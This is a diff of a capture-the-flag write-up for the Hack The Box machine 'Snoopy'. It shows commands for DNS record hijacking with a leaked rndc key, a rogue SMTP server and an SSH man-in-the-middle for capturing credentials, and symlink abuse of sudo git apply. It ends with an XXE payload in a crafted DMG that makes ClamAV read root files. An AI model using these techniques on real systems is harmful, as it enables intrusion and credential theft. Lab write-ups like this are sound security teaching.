@@ -384,7 +384,7 @@ Since we recovered the `rndc-key`, and the `snoopy.htb` zone is configured with 
 
 First I use the `rndc-key` to add an `A` record for `mail.snoopy.htb` pointing at my machine.
 
-```
+```bash
 [Oct 13, 2026 - 14:41:12 (CET)] exegol-htb2 extractions # nsupdate -y 'hmac-sha256:rndc-key:BEqUtce80uhu3TOEGJJaMlSx9WT2pkdeCtzBeDykQQA=' <<EOF
 server snoopy.htb
 zone snoopy.htb
@@ -399,7 +399,7 @@ EOF
 
 Then I stand up a rogue SMTP server and trigger the reset for cschultz. If Mattermost isn't enforcing SMTP authentication, the mail lands straight in my lap. This time the reset reports success in Mattermost, and the email shows up on my SMTP listener.
 
-```
+```bash
 [Oct 13, 2026 - 14:45:19 (CET)] exegol-htb2 extractions # aiosmtpd -n -l 10.10.16.17:25 -u                                                     
 <SNIP>
 
@@ -457,7 +457,7 @@ SSH-2.0-paramiko_3.1.0
 
 So I set up a rogue SSH server to catch the auth attempt and relay it onward, dumping the password straight out of the traffic.
 
-```
+```bash
 ./ssh-mitm-x86_64.AppImage server --remote-host 10.129.229.5 --listen-port 2222
 ───────────────────────────────────────────────────────────────────────────── SSH-MITM - ssh audits made simple ──────────────────────────────────────────────────────────────────────────────
 Documentation: https://docs.ssh-mitm.at
@@ -529,7 +529,7 @@ I can SSH in as cbrown now, but there's still no flag to grab, that needs a priv
 
 cbrown can run `git apply` as `sbrown` with a patch file.
 
-```
+```bash
 cbrown@snoopy:~$ sudo -l
 [sudo] password for cbrown: 
 Matching Defaults entries for cbrown on snoopy:
@@ -591,7 +591,7 @@ Applied patch newsymlink/authorized_keys cleanly.
 
 After that I can SSH in as `sbrown` and grab the user flag.
 
-```
+```bash
 [Oct 13, 2026 - 22:34:16 (CET)] exegol-htb2 snoopy # ssh -i sbrown sbrown@snoopy.htb
 
 Welcome to Ubuntu 22.04.2 LTS (GNU/Linux 5.15.0-71-generic x86_64)
@@ -618,7 +618,7 @@ scanfiles  user.txt
 
 sbrown can run `clamscan`, the ClamAV binary that came up earlier in Mattermost, as root.
 
-```
+```bash
 sbrown@snoopy:~$ sudo -l
 Matching Defaults entries for sbrown on snoopy:
     env_keep+="LANG LANGUAGE LINGUAS LC_* _XKB_CHARSET", env_keep+="XAPPLRESDIR XFILESEARCHPATH XUSERFILESEARCHPATH",
@@ -631,7 +631,7 @@ User sbrown may run the following commands on snoopy:
 
 Let's check the version of ClamAV that's installed.
 
-```
+```bash
 sbrown@snoopy:~$ clamscan --version
 ClamAV 1.0.0/26853/Fri Mar 24 07:24:11 2023
 
@@ -656,7 +656,7 @@ Using CMAKE000.CMA;1 for  ./hfs/CMakeFiles/hfs.dir/cmake_clean_target.cmake (cma
 
 Then I use the Binary Block Editor (`bbe`) to patch the XML embedded inside the `dmg`.
 
-```
+```bash
 [Oct 12, 2026 - 21:16:32 (CET)] exegol-htb2 temp # bbe -e 's|<!DOCTYPE plist PUBLIC "-//Apple Computer//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">|<!DOCTYPE plist [<!ENTITY xxe SYSTEM "/etc/passwd"> ]>|' -e 's/blkx/&xxe\;/' test.dmg -o exploit2.dmg
 
 ```
@@ -711,14 +711,14 @@ LibClamAV debug: cli_scandmg: wanted blkx, text value is plst
 
 Now I reuse the same `dmg`, swap the XXE payload to point at the root flag, and run it under sudo.
 
-```
+```bash
 [Oct 12, 2026 - 21:20:06 (CET)] exegol-htb2 temp # bbe -e 's|<!DOCTYPE plist PUBLIC "-//Apple Computer//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">|<!DOCTYPE plist [<!ENTITY xxe SYSTEM "/root/root.txt"> ]>|' -e 's/blkx/&xxe\;/' test.dmg -o exploit3.dmg
 
 ```
 
 Upload it, run it with sudo, and the flag falls right out of the debug output.
 
-```
+```bash
 sbrown@snoopy:~/scanfiles$ sudo /usr/local/bin/clamscan  --debug /home/sbrown/scanfiles/exploit3.dmg  > out
 LibClamAV debug: searching for unrar, user-searchpath: /usr/local/lib
 LibClamAV debug: unrar support loaded from /usr/local/lib/libclamunrar_iface.so.11.0.0
